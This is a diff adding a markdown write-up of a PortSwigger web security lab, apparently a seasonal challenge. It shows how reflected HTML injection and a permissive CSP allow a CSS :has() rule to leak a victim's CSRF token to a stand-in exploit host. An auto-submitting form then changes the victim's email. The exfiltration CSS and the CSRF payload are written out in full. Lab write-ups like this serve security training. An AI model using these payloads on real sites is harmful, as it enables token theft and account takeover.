@@ -1,0 +1,52 @@
+---
+title: "Day 11: CSS exfiltration of CSRF token"
+description: "12 Days of Swigmas Day 11: reflected HTML injection plus a permissive CSP lets a :has() CSS rule leak frosty's hidden CSRF token character by character, then change her email."
+date: "2026-12-24"
+published: true
+---
+
+# Day 11: CSS exfiltration of CSRF token
+
+[12 Days of Swigmas](https://portswigger.net/burp/swigmas)
+
+This lab demonstrates the css-exploitation skill. The objective is to change the email address of frosty.
+
+**Login:** `wiener:mistletoe`
+
+1. Found a reflected HTML injection in `/my-account?email=`: the `email` query parameter is reflected unescaped inside the change-email input:
+
+```html
+<input required type="email" name="email" value="INJECTION">
+```
+
+2. The CSP allows inline styles and external images:
+
+```text
+style-src 'self' 'unsafe-inline'; img-src *; font-src *
+```
+
+3. Used CSS exfiltration with `:has()` to leak frosty's hidden CSRF token character by character from `/my-account`:
+
+```css
+*:has([value^="PREFIXc"]){background:url(//EXPLOIT-HOST/STEPc)}
+```
+
+Each victim visit leaked the matching next hex character through the exploit server access log. The target rejected URLs over about 2 KB, so candidates were tested in batches of 6 per delivery.
+
+4. Recovered frosty's 32-character CSRF token:
+
+```text
+168ce0bfd54d2799a7d3424dd1e720ec
+```
+
+5. Stored an auto-submitting form on the exploit server with the stolen CSRF token and a new email:
+
+```html
+<form action="https://0ad1005e03706306836dcdb9001300da.web-security-academy.net/my-account/change-email" method="POST">
+  <input type="hidden" name="csrf" value="168ce0bfd54d2799a7d3424dd1e720ec">
+  <input type="hidden" name="email" value="frosty@attacker.example">
+</form>
+<script>document.forms[0].submit();</script>
+```
+
+6. Delivered the exploit to the victim. The session cookie is `SameSite=None`, so the cross-site POST included frosty's session cookie and changed the email to `frosty@attacker.example`. Lab solved.
